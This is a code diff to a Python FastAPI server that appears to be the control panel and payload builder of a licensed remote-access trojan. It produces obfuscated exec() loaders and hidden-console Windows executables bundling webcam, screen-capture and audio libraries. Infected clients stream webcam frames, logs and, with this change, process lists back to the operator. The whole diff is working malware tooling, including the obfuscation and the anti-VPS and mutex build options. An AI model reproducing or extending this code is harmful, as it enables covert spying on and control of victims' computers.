@@ -1,9 +1,9 @@
 # language: Python, file: server.py, runtime: Python 3.11+
-import json, base64, secrets, time, asyncio, contextlib, bcrypt, os, zlib, requests, subprocess, tempfile, shutil
+import json, base64, secrets, time, asyncio, contextlib, bcrypt, os, zlib, requests, subprocess, tempfile, shutil, sys, zipfile
 from datetime import datetime, timedelta, timezone
 from contextlib import asynccontextmanager
 from fastapi import FastAPI, WebSocket, WebSocketDisconnect, Request, Response, Form, UploadFile, File
-from fastapi.responses import HTMLResponse, JSONResponse, FileResponse
+from fastapi.responses import HTMLResponse, JSONResponse, FileResponse, StreamingResponse
 import uvicorn
 import firebase_admin
 from firebase_admin import credentials, firestore
@@ -22,6 +22,7 @@ ADMIN_PASSWORD = os.environ.get("ADMIN_PASSWORD", "123")
 CONTACT = "@WebKaraTeam"
 PORT = int(os.environ.get("PORT", "10000"))
 
+# --- FIREBASE ---
 try:
     cred_path = "/etc/secrets/firebase-key.json"
     if os.path.exists(cred_path):
@@ -228,8 +229,9 @@ async def upload_chunk(request: Request, client_id: str = Form(...), file_id: st
         return {"status": "ok"}
     except Exception as e: return {"error": str(e)}
 
+# ================== ОБНОВЛЕННЫЙ БИЛДЕР ==================
 @app.post("/build_exe")
-async def build_exe(request: Request, name: str = Form("client"), mutex: str = Form("KARAR_DEFAULT"), comment: str = Form(""), stub: str = Form("python"), antivps: bool = Form(False)):
+async def build_exe(request: Request, name: str = Form("client"), mutex: str = Form("KARAR_DEFAULT"), comment: str = Form(""), stub: str = Form("python"), antivps: bool = Form(False), build_type: str = Form("py")):
     session = await validate_session(request.cookies.get("session_token"))
     if not session: return JSONResponse({"error": "Not auth"}, status_code=403)
     
@@ -270,7 +272,8 @@ async def build_exe(request: Request, name: str = Form("client"), mutex: str = F
         db.collection("client_tokens").document(client_id).set({"token": token, "owner": owner, "name": client_id})
     await _to_thread(_reg)
 
-    if stub == "python":
+    # --- ЕСЛИ PYTHON ---
+    if build_type == "py" or stub == "python":
         compressed = zlib.compress(final_payload.encode())
         xor_key = secrets.token_bytes(16)
         key_b64 = base64.b64encode(xor_key).decode()
@@ -285,7 +288,49 @@ exec(zlib.decompress(raw).decode())
 """
         return Response(content=loader, media_type="text/plain", headers={"Content-Disposition": f"attachment; filename={safe_name}.py"})
 
-    return JSONResponse({"error": "Only Python is supported"}, status_code=400)
+    # --- ЕСЛИ EXE ---
+    elif build_type == "exe":
+        try:
+            # Проверяем наличие pyinstaller
+            try:
+                subprocess.run([sys.executable, "-m", "PyInstaller", "--version"], check=True, capture_output=True)
+            except:
+                # Устанавливаем pyinstaller, если нет
+                subprocess.run([sys.executable, "-m", "pip", "install", "pyinstaller"], check=True, capture_output=True)
+
+            # Создаем временную папку для сборки
+            temp_dir = tempfile.mkdtemp()
+            script_path = os.path.join(temp_dir, "client.py")
+            
+            with open(script_path, "w", encoding="utf-8") as f:
+                f.write(final_payload)
+
+            # Собираем EXE
+            # --noconsole (без CMD), --onefile (всё в одном), --collect-all (библиотеки)
+            cmd = [
+                sys.executable, "-m", "PyInstaller",
+                "--noconfirm", "--onefile", "--noconsole",
+                "--collect-all", "cv2",
+                "--collect-all", "numpy",
+                "--collect-all", "mss",
+                "--collect-all", "websockets",
+                "--collect-all", "sounddevice",
+                "--hidden-import", "tkinter",
+                "--name", safe_name,
+                script_path
+            ]
+            subprocess.run(cmd, cwd=temp_dir, check=True, capture_output=True)
+
+            exe_path = os.path.join(temp_dir, "dist", f"{safe_name}.exe")
+            if not os.path.exists(exe_path):
+                return JSONResponse({"error": "EXE not built"}, status_code=500)
+
+            return FileResponse(exe_path, media_type="application/octet-stream", headers={"Content-Disposition": f"attachment; filename={safe_name}.exe"})
+        
+        except Exception as e:
+            return JSONResponse({"error": f"Build failed: {str(e)}"}, status_code=500)
+
+    return JSONResponse({"error": "Unknown build type"}, status_code=400)
 
 _notify_lock = asyncio.Lock()
 _notify_pending = False
@@ -374,7 +419,6 @@ async def websocket_client(websocket: WebSocket, client_id: str, token: str = ""
     await websocket.accept()
     key = client_id.lower()
     
-    # Проверка лицензии у владельца
     def _check_owner_license():
         doc = db.collection("client_tokens").document(key).get()
         if not doc.exists: return None
@@ -430,8 +474,8 @@ async def websocket_client(websocket: WebSocket, client_id: str, token: str = ""
             mtype = msg.get("type")
             if mtype == "ping":
                 await websocket.send_text(json.dumps({"type": "pong"}))
-            elif mtype in ["log", "message", "webcam_frame"]:
-                await _broadcast_admin(json.dumps({"type": mtype, "client_id": key, "text": msg.get("text", ""), "data": msg.get("data", "")}), info.get("owner"))
+            elif mtype in ["log", "message", "webcam_frame", "proc_list"]:
+                await _broadcast_admin(json.dumps({"type": mtype, "client_id": key, "text": msg.get("text", ""), "data": msg.get("data", ""), "procs": msg.get("procs", [])}), info.get("owner"))
     except: pass
     finally:
         cur = clients.get(key)
